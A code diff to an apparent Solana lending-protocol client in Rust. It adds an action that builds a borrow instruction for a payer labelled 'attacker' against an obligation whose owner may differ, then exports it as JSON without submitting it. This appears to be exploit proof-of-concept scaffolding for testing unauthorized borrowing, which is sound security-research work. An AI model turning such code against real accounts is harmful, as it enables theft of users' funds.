@@ -2,6 +2,7 @@ use std::{env, str::FromStr};
 
 use klend_interface::{
     helpers::{
+        borrow::borrow as build_borrow,
         refresh::{refresh_obligation, refresh_reserve},
         ObligationInfo, ReserveInfo,
     },
@@ -215,6 +216,29 @@ fn main() -> Result<(), Box<dyn std::error::Error>> {
                 "deposit_reserves":obligation_info.deposit_reserves,
                 "borrow_reserves":obligation_info.borrow_reserves,
                 "referrer":obligation_info.referrer
+            }));
+        }
+        "export_borrow_bundle" => {
+            let user_destination = ata(&payer.pubkey(), &sol_state.liquidity.mint_pubkey, &sol_state.liquidity.token_program);
+            let borrow_instructions = build_borrow(
+                payer.pubkey(),
+                sol_info,
+                &obligation_info,
+                &all_reserve_infos,
+                user_destination,
+                amount,
+                None,
+            );
+            let borrow_ix = borrow_instructions.last().ok_or("borrow helper returned no instruction")?;
+            println!("{}", json!({
+                "action":action,
+                "attacker":payer.pubkey().to_string(),
+                "obligation_owner":obligation_state.owner.to_string(),
+                "owner_matches":obligation_state.owner == payer.pubkey(),
+                "user_destination_liquidity":user_destination.to_string(),
+                "borrow_instruction":instruction_json(borrow_ix),
+                "amount_lamports":amount,
+                "mainnet_transaction_submitted":false
             }));
         }
         "export_liquidation_bundle" => {
